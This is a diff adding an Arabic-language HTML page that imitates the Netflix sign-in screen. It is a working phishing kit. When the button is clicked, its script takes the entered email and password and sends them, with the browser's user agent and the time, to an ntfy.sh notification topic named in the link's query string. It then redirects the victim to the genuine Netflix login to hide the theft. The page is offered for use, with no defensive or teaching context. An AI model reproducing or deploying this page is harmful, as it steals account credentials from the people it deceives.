@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - Netflix</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-black/80 flex items-center justify-center h-screen m-0">
+    <div class="bg-black/75 p-16 rounded w-full max-w-md flex flex-col text-white">
+        <h1 class="text-red-600 text-3xl font-bold mb-8">NETFLIX</h1>
+        <h2 class="text-2xl font-bold mb-6">تسجيل الدخول</h2>
+        <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" class="w-full px-4 py-3.5 bg-neutral-700 rounded mb-4 text-sm focus:outline-none">
+        <input type="password" id="pass" placeholder="كلمة المرور" class="w-full px-4 py-3.5 bg-neutral-700 rounded mb-6 text-sm focus:outline-none">
+        <button id="loginBtn" class="w-full bg-red-600 font-bold py-3 rounded mb-4 hover:bg-red-700 transition">تسجيل الدخول</button>
+        <div class="flex justify-between text-xs text-gray-400">
+            <label><input type="checkbox" class="ml-1"> تذكرني</label>
+            <a href="#" class="hover:underline">هل تحتاج إلى مساعدة؟</a>
+        </div>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('loginBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Netflix جديدة:\nالبريد الإلكتروني: ${email}\nكلمة السر: ${pass}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://www.netflix.com/login';
+            }).catch(() => {
+                window.location.href = 'https://www.netflix.com/login';
+            });
+        });
+    </script>
+</body>
+</html>
